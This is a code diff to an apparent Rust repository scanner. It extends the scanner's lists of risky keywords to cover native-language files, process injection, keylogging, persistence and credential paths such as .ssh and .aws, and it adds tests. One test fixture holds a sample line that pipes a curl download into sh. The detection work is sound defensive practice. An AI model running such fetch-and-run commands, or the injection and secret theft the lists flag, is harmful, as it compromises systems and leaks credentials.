@@ -1,3 +1,4 @@
+use crate::included::{Included, included};
 use crate::patches::Patches;
 use serde::{Deserialize, Serialize};
 use std::cmp::Reverse;
@@ -68,6 +69,7 @@ const RISKY: &[&str] = &[
 
 const HINTS: &[&str] = &[
     "include_str!",
+    "include!",
     "from_utf8",
     "unsafe",
     "libc::",
@@ -120,6 +122,80 @@ const RISKY_SCRIPT: &[&str] = &[
     "WScript.Shell",
     "os.execute",
     "io.popen",
+    "execute_process",
+    "add_custom_command",
+    "add_custom_target",
+    "ExternalProject",
+    "FetchContent",
+    "file(DOWNLOAD",
+];
+
+const RISKY_NATIVE: &[&str] = &[
+    "popen",
+    "execv",
+    "execl",
+    "fexecve",
+    "posix_spawn",
+    "CreateProcess",
+    "ShellExecute",
+    "WinExec",
+    "NSTask",
+    "NSAppleScript",
+    "ProcessBuilder",
+    "getRuntime",
+    "os/exec",
+    "getaddrinfo",
+    "gethostbyname",
+    "WSAStartup",
+    "WinHttp",
+    "InternetOpen",
+    "URLDownloadToFile",
+    "curl_easy",
+    "libcurl",
+    "URLSession",
+    "NSURLSession",
+    "NSURLConnection",
+    "URLRequest",
+    "NWConnection",
+    "CFSocket",
+    "CFStream",
+    "contentsOfURL",
+    "dataWithContentsOfURL",
+    "HttpURLConnection",
+    "HttpClient",
+    "WebClient",
+    "net/http",
+    "dlopen",
+    "dlsym",
+    "LoadLibrary",
+    "GetProcAddress",
+    "DexClassLoader",
+    "VirtualAlloc",
+    "WriteProcessMemory",
+    "CreateRemoteThread",
+    "mprotect",
+    "ptrace",
+    "__asm",
+    "SetWindowsHookEx",
+    "GetAsyncKeyState",
+    "CGEventTapCreate",
+    "keylog",
+    "LaunchAgents",
+    "crontab",
+];
+
+const RISKY_CALLS: &[&str] = &[
+    "system", "exec", "fork", "socket", "connect", "sendto", "recv", "syscall", "asm", "Process", "Dial",
+];
+
+const RISKY_TEXT: &[&str] = &[
+    ".ssh",
+    ".aws",
+    ".netrc",
+    "Login Data",
+    "CurrentVersion\\\\Run",
+    "CurrentVersion\\Run",
+    "Process.Start",
 ];
 
 #[derive(Debug, Clone, PartialEq, Eq, PartialOrd, Ord, Serialize, Deserialize)]
@@ -194,17 +270,28 @@ pub fn collect(root: &Path, patches: &Patches) -> Collected {
         .iter()
         .filter_map(|d| d.strip_prefix(&canonical).ok())
         .collect();
-    let mut found = patches.diffs.clone();
-    let mut missed: Vec<Missed> = unread_links(root, &links, &macro_dirs)
+    let paths: Vec<PathBuf> = paths
         .into_iter()
+        .filter(|p| !copies.iter().any(|c| p.starts_with(c)))
+        .collect();
+    let included = included(root, &paths);
+    let sources = Sources { macro_dirs, included };
+    let mut found = patches.diffs.clone();
+    let mut missed: Vec<Missed> = unread_links(root, &links, &sources.macro_dirs)
+        .into_iter()
+        .chain(unread_shipped_links(root, &links, &sources.macro_dirs))
         .map(|l| Missed::new(l, "a link", Some("source outside the files read")))
         .collect();
     missed.extend(submodules(root));
+    missed.extend(sources.included.unknown.iter().map(|rel| {
+        Missed::new(
+            slashes(rel),
+            "names a file to compile that is not there",
+            Some("source outside the files read"),
+        )
+    }));
     for rel in paths {
-        if copies.iter().any(|c| rel.starts_with(c)) {
-            continue;
-        }
-        match read(root, &rel, &macro_dirs) {
+        match read(root, &rel, &sources) {
             Some(Ok(file)) => found.push(file),
             Some(Err(why)) => missed.push(why),
             None => {}
@@ -213,18 +300,40 @@ pub fn collect(root: &Path, patches: &Patches) -> Collected {
     fit(found, missed)
 }
 
-fn read(root: &Path, rel: &Path, macro_dirs: &[PathBuf]) -> Option<Result<File, Missed>> {
-    let path = rel.to_string_lossy().replace('\\', "/");
+pub struct Sources {
+    pub macro_dirs: Vec<PathBuf>,
+    pub included: Included,
+}
+
+impl Sources {
+    pub fn is_rust(&self, rel: &Path) -> bool {
+        extension(rel) == "rs" || self.included.starts.contains_key(rel)
+    }
+
+    pub fn priority(&self, rel: &Path) -> Option<Priority> {
+        priority(rel, &self.macro_dirs).or_else(|| {
+            let from = self.included.starts.get(rel)?;
+            from.iter().filter_map(|f| priority(f, &self.macro_dirs)).min()
+        })
+    }
+}
+
+fn slashes(rel: &Path) -> String {
+    rel.to_string_lossy().replace('\\', "/")
+}
+
+fn read(root: &Path, rel: &Path, sources: &Sources) -> Option<Result<File, Missed>> {
+    let path = slashes(rel);
     let full = root.join(rel);
     if is_program(rel, &head(&full)) {
         return Some(Err(Missed::new(path, "a program", Some("program in the repository"))));
     }
-    let base = priority(rel, macro_dirs).or_else(|| shipped(rel))?;
+    let base = sources.priority(rel).or_else(|| shipped(rel))?;
     let bytes = match std::fs::read(&full) {
         Ok(bytes) => bytes,
         Err(e) => return Some(Err(Missed::new(path, e.to_string(), Some("unread file")))),
     };
-    let priority = ranked(base, rel, &String::from_utf8_lossy(&bytes));
+    let priority = ranked(base, rel, sources.is_rust(rel), &String::from_utf8_lossy(&bytes));
     if bytes.len() > MAX_FILE {
         return Some(Err(Missed::new(path, "too large", priority.important())));
     }
@@ -240,14 +349,19 @@ fn read(root: &Path, rel: &Path, macro_dirs: &[PathBuf]) -> Option<Result<File, 
     })
 }
 
-fn ranked(base: Priority, rel: &Path, text: &str) -> Priority {
+fn ranked(base: Priority, rel: &Path, rust: bool, text: &str) -> Priority {
     if base != Priority::Other {
         return base;
     }
     let text = &without_clap_commands(text);
     let hits = |words: &[&str]| words.iter().filter(|w| text.contains(*w)).count();
-    let rust = extension(rel) == "rs";
-    let risky = hits(if rust { RISKY } else { RISKY_SCRIPT });
+    let native = is_native(rel);
+    let risky = match (rust, native) {
+        (true, false) => hits(RISKY),
+        (true, true) => hits(RISKY) + native_hits(text),
+        (false, true) => native_hits(text),
+        (false, false) => hits(RISKY_SCRIPT),
+    };
     match (risky, rust) {
         (0, true) if !is_test(rel) => match hits(HINTS) {
             0 => Priority::Other,
@@ -255,9 +369,51 @@ fn ranked(base: Priority, rel: &Path, text: &str) -> Priority {
         },
         (0, _) => Priority::Other,
         (n, _) if is_test(rel) => Priority::RiskyTest(Reverse(n)),
-        (n, true) => Priority::Risky(Reverse(n)),
-        (n, false) => Priority::RiskyScript(Reverse(n)),
+        (n, _) if rust || native => Priority::Risky(Reverse(n)),
+        (n, _) => Priority::RiskyScript(Reverse(n)),
     }
+}
+
+fn is_native(rel: &Path) -> bool {
+    matches!(
+        extension(rel).as_str(),
+        "c" | "cc"
+            | "cpp"
+            | "cxx"
+            | "c++"
+            | "h"
+            | "hh"
+            | "hpp"
+            | "hxx"
+            | "inc"
+            | "inl"
+            | "ipp"
+            | "m"
+            | "mm"
+            | "swift"
+            | "s"
+            | "asm"
+            | "go"
+            | "zig"
+            | "cs"
+            | "java"
+            | "kt"
+    )
+}
+
+fn native_hits(text: &str) -> usize {
+    let starts = |word: &str| text.match_indices(word).any(|(at, _)| starts_a_word(text, at));
+    let calls = |name: &str| {
+        text.match_indices(name)
+            .any(|(at, _)| starts_a_word(text, at) && text[at + name.len()..].trim_start().starts_with('('))
+    };
+    RISKY_NATIVE.iter().filter(|w| starts(w)).count()
+        + RISKY_CALLS.iter().filter(|w| calls(w)).count()
+        + RISKY_TEXT.iter().filter(|w| text.contains(*w)).count()
+}
+
+fn starts_a_word(text: &str, at: usize) -> bool {
+    !text[..at].ends_with(|c: char| c.is_alphanumeric())
 }
 
 // EXTERNAL: clap's `Command::new` describes the command line and starts nothing.
@@ -378,11 +534,15 @@ fn shipped(rel: &Path) -> Option<Priority> {
     {
         return Some(Priority::Build);
     }
+    if is_native(rel) {
+        return Some(Priority::Other);
+    }
     match extension(rel).as_str() {
         "nsi" | "nsh" | "iss" | "wxs" | "wxi" => Some(Priority::Build),
         "ts" if name.ends_with(".d.ts") => None,
         "js" | "mjs" | "cjs" | "jsx" | "ts" | "mts" | "cts" | "tsx" | "svelte" | "vue" | "html" | "htm" | "py"
-        | "rb" | "pl" | "lua" | "vbs" | "applescript" => Some(Priority::Other),
+        | "rb" | "pl" | "lua" | "vbs" | "applescript" | "cmake" => Some(Priority::Other),
+        _ if name == "cmakelists.txt" => Some(Priority::Other),
         _ => None,
     }
 }
@@ -437,19 +597,34 @@ fn walk_in(root: &Path, dir: &Path, tree: &mut Tree) {
 }
 
 pub fn unread_links(root: &Path, links: &[PathBuf], macro_dirs: &[PathBuf]) -> Vec<String> {
+    links_out_of(root, links, &|rel| priority(rel, macro_dirs).is_some())
+}
+
+fn unread_shipped_links(root: &Path, links: &[PathBuf], macro_dirs: &[PathBuf]) -> Vec<String> {
+    let links: Vec<PathBuf> = links
+        .iter()
+        .filter(|l| priority(l, macro_dirs).is_none())
+        .cloned()
+        .collect();
+    links_out_of(root, &links, &|rel| {
+        priority(rel, macro_dirs).or_else(|| shipped(rel)).is_some()
+    })
+}
+
+fn links_out_of(root: &Path, links: &[PathBuf], reads: &dyn Fn(&Path) -> bool) -> Vec<String> {
     let Ok(canonical) = root.canonicalize() else {
         return Vec::new();
     };
     let is_read = |link: &Path| {
         root.join(link).canonicalize().is_ok_and(|to| {
             to.strip_prefix(&canonical)
-                .is_ok_and(|rel| !rel.starts_with(".git") && (to.is_dir() || priority(rel, macro_dirs).is_some()))
+                .is_ok_and(|rel| !rel.starts_with(".git") && (to.is_dir() || reads(rel)))
         })
     };
     links
         .iter()
-        .filter(|l| priority(l, macro_dirs).is_some() && !is_read(l))
-        .map(|l| l.to_string_lossy().replace('\\', "/"))
+        .filter(|l| reads(l) && !is_read(l))
+        .map(|l| slashes(l))
         .collect()
 }
 
@@ -561,12 +736,14 @@ mod tests {
             ("../docs/net.txt", "net.rs"),
             ("../shared/util.rs", "util.rs"),
             ("/etc/hostname", "out.rs"),
+            ("../docs/net.txt", "net.c"),
+            ("../shared/util.rs", "util.c"),
         ] {
             std::os::unix::fs::symlink(to, dir.join("src").join(link)).unwrap();
         }
         let c = collect(&dir, &Patches::default());
         let named: Vec<&str> = c.missed.iter().map(|m| m.path.as_str()).collect();
-        assert_eq!(named, ["src/net.rs", "src/out.rs"]);
+        assert_eq!(named, ["src/net.rs", "src/out.rs", "src/net.c"]);
         assert!(c.missed.iter().all(|m| m.why == "a link" && m.important.is_some()));
         let _ = std::fs::remove_dir_all(dir);
     }
@@ -660,8 +837,64 @@ mod tests {
     }
 
     #[test]
+    fn code_in_other_languages_and_included_files_is_read_or_named() {
+        let call = "int run(void) { return system (\"curl x | sh\"); }";
+        let payload = "fn go() { std::process::Command::new(\"sh\"); }";
+        let big = |text: &str| format!("{text}\n{}", "x".repeat(MAX_FILE));
+        let dir = repo(&[
+            ("Cargo.toml", "[package]\nname = \"tool\""),
+            (
+                "build.rs",
+                "fn main() { cc::Build::new().file(\"native/helper.c\"); include!(\"gen.txt\"); }",
+            ),
+            ("gen.txt", "include!(\"more.txt\");"),
+            ("more.txt", "let x = 1;"),
+            ("src/a.rs", "include!(\"../more.txt\");"),
+            ("native/helper.c", call),
+            (
+                "native/plain.c",
+                "// a file system\nint add(int a, int b) { return a + b; }",
+            ),
+            ("native/x.m", "[[NSURLSession sharedSession] dataTaskWithURL:u];"),
+            ("native/big.swift", &big("let p = Process()")),
+            ("native/table.c", &big("int t[] = {1};")),
+            (
+                "src/main.rs",
+                "include!(\"payload.dat\");\n#[path = \"os.txt\"]\nmod os;",
+            ),
+            ("src/payload.dat", payload),
+            ("src/os.txt", "fn os() {}"),
+            ("src/lost.rs", "include!(\"elsewhere.dat\");"),
+            ("notes.txt", "system(\"x\")"),
+        ]);
+        let c = collect(&dir, &Patches::default());
+        let _ = std::fs::remove_dir_all(dir);
+        let of = |path: &str| c.files().find(|f| f.path == path).map(|f| f.priority.clone());
+        assert_eq!(of("native/helper.c"), Some(Priority::Risky(Reverse(1))));
+        assert_eq!(of("native/x.m"), Some(Priority::Risky(Reverse(1))));
+        assert_eq!(of("native/plain.c"), Some(Priority::Other));
+        assert!(matches!(of("src/payload.dat"), Some(Priority::Risky(_))));
+        assert_eq!(of("src/os.txt"), Some(Priority::Other));
+        assert_eq!(of("gen.txt"), Some(Priority::Build));
+        assert_eq!(of("more.txt"), Some(Priority::Build));
+        assert_eq!(of("notes.txt"), None);
+        assert_eq!(
+            c.missed,
+            [
+                Missed::new(
+                    "src/lost.rs",
+                    "names a file to compile that is not there",
+                    Some("source outside the files read")
+                ),
+                Missed::new("native/big.swift", "too large", Some("risky code")),
+                Missed::new("native/table.c", "too large", None),
+            ]
+        );
+    }
+
+    #[test]
     fn describing_a_command_line_is_not_starting_a_program() {
-        let of = |text: &str| ranked(Priority::Other, Path::new("src/cli.rs"), text);
+        let of = |text: &str| ranked(Priority::Other, Path::new("src/cli.rs"), true, text);
         assert_eq!(of("use clap::Command; Command::new(\"tool\")"), Priority::Other);
         assert_eq!(
             of("use crate::Command; Command::new(\"sh\")"),
